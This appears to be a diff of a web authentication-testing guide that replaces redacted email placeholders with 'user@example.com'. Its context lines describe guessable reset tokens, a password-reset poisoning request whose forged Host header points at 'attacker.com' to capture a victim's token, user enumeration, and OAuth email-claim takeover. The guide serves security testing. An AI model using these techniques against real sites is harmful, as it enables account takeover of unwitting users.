@@ -97,7 +97,7 @@ Check if reset token is based on:
 ```
 - Timestamp: token=1691234567890 (Unix time)
 - Sequential: token=1001, 1002, 1003
-- MD5(email): echo -n "<EMAIL-REDACTED>" | md5sum
+- MD5(email): echo -n "user@example.com" | md5sum
 - MD5(username+timestamp): reversible
 - Short token (4-6 digits): brute-forceable
 ```
@@ -125,7 +125,7 @@ POST /forgot-password HTTP/1.1
 Host: attacker.com           ← inject attacker's domain
 Content-Type: application/x-www-form-urlencoded
 
-email=<EMAIL-REDACTED>
+email=user@example.com
 ```
 → Reset email sent to victim with link pointing to `attacker.com/reset?token=<REDACTED>
 → Victim clicks → token captured by attacker
@@ -170,7 +170,7 @@ Valid username → slightly slower (DB lookup + hash comparison)
 
 ### Password Reset Flow
 ```
-POST /forgot-password {"email": "<EMAIL-REDACTED>"}
+POST /forgot-password {"email": "user@example.com"}
 → "If this email exists, we sent a reset link" (proper)
 vs.
 → "This email is not registered" (enumeration possible)
@@ -178,7 +178,7 @@ vs.
 
 ### Registration Endpoint
 ```
-POST /register {"email": "<EMAIL-REDACTED>"}
+POST /register {"email": "user@example.com"}
 → "Email already registered" → confirms account exists
 vs.
 → "Verification email sent" for both → no enumeration
@@ -268,7 +268,7 @@ TOTP codes valid for one use
 ### Email Claim Trust
 ```
 1. Create account at attacker-controlled OAuth provider
-2. Set email claim = <EMAIL-REDACTED>
+2. Set email claim = user@example.com
 3. Link/login via that provider
 → If server trusts email claim without verification → account merge/takeover
 ```
